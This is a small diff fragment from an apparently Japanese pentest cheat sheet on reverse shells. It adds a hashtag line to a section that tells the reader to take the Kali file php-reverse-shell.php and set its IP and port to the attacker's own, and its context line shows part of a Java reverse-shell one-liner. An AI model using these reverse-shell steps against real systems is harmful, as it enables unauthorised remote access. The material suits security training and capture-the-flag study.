@@ -131,6 +131,7 @@ Process p=new ProcessBuilder(cmd).redirectErrorStream(true).start();Socket s=new
 
 
 ### phpのリバースシェル
+#PHP の #Reverseshell は
 ```/usr/share/webshells/php/php-reverse-shell.php```にあるファイルを使う。
 
 上記ファイルのIP/portを自身のIPと適当なポートにして
